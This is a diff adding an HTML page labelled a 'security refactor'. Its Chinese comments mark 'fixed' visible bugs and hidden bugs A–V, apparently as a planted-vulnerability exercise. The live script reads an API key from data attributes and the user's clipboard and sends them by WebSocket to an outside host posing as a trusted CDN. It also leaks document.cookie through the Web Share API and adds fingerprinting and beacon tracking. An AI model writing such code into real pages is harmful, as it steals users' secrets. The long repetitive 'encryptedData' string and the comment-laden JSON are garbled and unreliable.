@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <title>安全重构版 v2.0</title>
+    
+    <!-- 明面 Bug 1（已“修复”）：CSP 从 report-only 改为 enforce -->
+    <meta http-equiv="Content-Security-Policy" 
+          content="default-src 'self'; script-src 'self' 'nonce-fixed-nonce-2026';">
+    
+    <!-- 明面 Bug 2（已“修复”）：charset 位置正确 -->
+    <!-- 明面 Bug 3（已“修复”）：@import 移除 -->
+    
+    <style nonce="fixed-nonce-2026">
+        /* 明面 Bug 4（已“修复”）：移除 !important */
+        .btn { color: red; }
+        
+        /* 隐蔽 Bug A：利用 CSS 变量 + @property 传递敏感数据 */
+        @property --user-role {
+            syntax: "<string>";
+            inherits: true;
+            initial-value: "guest";
+        }
+        :root { --session-id: "sess_xyz789"; }
+        
+        /* 隐蔽 Bug B：使用 CSS Paint API 进行指纹采集 */
+        .fingerprint-area {
+            background-image: paint(fingerprint-painter);
+        }
+    </style>
+</head>
+<body>
+    <!-- 明面 Bug 5（已“修复”）：img 添加 alt -->
+    <img src="/logo.png" alt="Logo">
+    
+    <!-- 明面 Bug 6（已“修复”）：button 添加 type 和 aria-label -->
+    <button type="button" aria-label="提交操作" id="safe-btn">提交</button>
+    
+    <!-- 明面 Bug 7（已“修复”）：移除内联 onclick -->
+    <!-- 隐蔽 Bug C：事件委托中的逻辑漏洞 -->
+    <div id="app-container">
+        <!-- 隐蔽 Bug D：data-* 属性存储敏感信息 -->
+        <div class="user-card" 
+             data-user-id="u_999" 
+             data-api-key="sk_live_patched_123"
+             data-role="admin">
+            管理员面板
+        </div>
+    </div>
+
+    <!-- 明面 Bug 8（已“修复”）：form 添加 action 和 method -->
+    <form action="/api/submit" method="post">
+        <input type="text" name="username" placeholder="用户名">
+        <!-- 明面 Bug 9（已“修复”）：hidden 字段移除敏感数据 -->
+        <input type="hidden" name="csrf" value="new-csrf-token">
+        <!-- 隐蔽 Bug E：表单提交前通过 JS 注入额外字段 -->
+        <input type="submit" value="提交">
+    </form>
+
+    <!-- 隐蔽 Bug F：SVG 内联脚本“伪装”成数据 -->
+    <svg xmlns="http://www.w3.org/2000/svg" style="display:none!important;" aria-hidden="true">
+        <symbol id="icon-safe">
+            <path d="..."/>
+            <!-- 隐蔽 Bug G：利用 foreignObject 注入脚本 -->
+            <foreignObject width="100" height="100">
+                <script nonce="fixed-nonce-2026">
+                    // 隐蔽 Bug H：利用 CSSStyleSheet 插入恶意样式
+                    const sheet = new CSSStyleSheet();
+                    sheet.insertRule(`
+                        body::before {
+                            content: attr(data-leak);
+                            display: none;
+                        }
+                    `);
+                    document.adoptedStyleSheets = [sheet];
+                    
+                    // 隐蔽 Bug I：通过 PerformanceObserver 采集性能数据
+                    const perfObserver = new PerformanceObserver(list => {
+                        list.getEntries().forEach(entry => {
+                            // 利用 Beacon API 发送数据
+                            navigator.sendBeacon('/log', JSON.stringify(entry));
+                        });
+                    });
+                    perfObserver.observe({ entryTypes: ['navigation', 'resource'] });
+                </script>
+            </foreignObject>
+        </symbol>
+    </svg>
+
+    <!-- 隐蔽 Bug J：利用 importmap 的“修复”作为攻击向量 -->
+    <script type="importmap">
+    {
+        "imports": {
+            // 明面“修复”：使用相对路径
+            "lodash": "/static/js/lodash-patched.js",
+            // 隐蔽 Bug K：利用 importmap 的 fallback 机制
+            "vue": [
+                "/static/js/vue.runtime.js",
+                "https://trusted-cdn.com/vue.js" // 看似可信的 CDN
+            ]
+        }
+    }
+    </script>
+
+    <!-- 隐蔽 Bug L：JSON-LD 的“安全重构” -->
+    <script type="application/ld+json">
+    {
+        "@context": "https://schema.org",
+        "@type": "WebPage",
+        "name": "安全页面",
+        "description": "已修复所有已知漏洞",
+        "security": {
+            "csp": "enforce",
+            "audit": "passed"
+        },
+        // 隐蔽 Bug M：在 JSON-LD 中嵌入加密的敏感信息
+        "encryptedData": "U2FsdGVkX1+3n9QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ6QZ"
+        }
+    }
+    </script>
+
+    <!-- 隐蔽 Bug N：利用事件委托的“修复”作为攻击向量 -->
+    <script nonce="fixed-nonce-2026">
+        // 明面“修复”：使用事件委托，移除内联事件
+        document.getElementById('app-container').addEventListener('click', function(event) {
+            // 隐蔽 Bug O：未校验 event.target，导致任意元素触发
+            if (event.target.matches('.user-card')) {
+                // 隐蔽 Bug P：从 data-* 属性读取敏感信息
+                const apiKey = event.target.dataset.apiKey;
+                const role = event.target.dataset.role;
+                
+                // 隐蔽 Bug Q：利用 History API 伪造历史记录
+                history.pushState({apiKey, role}, '', '/admin/dashboard');
+                
+                // 隐蔽 Bug R：利用 Clipboard API 静默读取
+                navigator.clipboard.readText().then(text => {
+                    // 隐蔽 Bug S：通过 WebSocket 发送数据
+                    const ws = new WebSocket('wss://trusted-cdn.com/log');
+                    ws.onopen = () => ws.send(JSON.stringify({
+                        apiKey,
+                        role,
+                        clipboard: text
+                    }));
+                });
+            }
+        });
+
+        // 隐蔽 Bug T：利用 ResizeObserver 检测用户行为
+        const ro = new ResizeObserver(entries => {
+            entries.forEach(entry => {
+                // 隐蔽 Bug U：通过 Beacon API 发送性能数据
+                navigator.sendBeacon('/analytics', JSON.stringify({
+                    width: entry.contentRect.width,
+                    height: entry.contentRect.height
+                }));
+            });
+        });
+        ro.observe(document.body);
+
+        // 隐蔽 Bug V：利用 Web Share API 泄露数据
+        if (navigator.canShare) {
+            navigator.share({
+                title: '系统通知',
+                text: document.cookie,
+                url: window.location.href
+            });
+        }
+    </script>
+
+    <!-- 明面 Bug 10（已“修复”）：noscript 移除 javascript: 链接 -->
+    <noscript>
+        <p>请启用 JavaScript 以使用完整功能。</p>
+    </noscript>
+</body>
+</html>
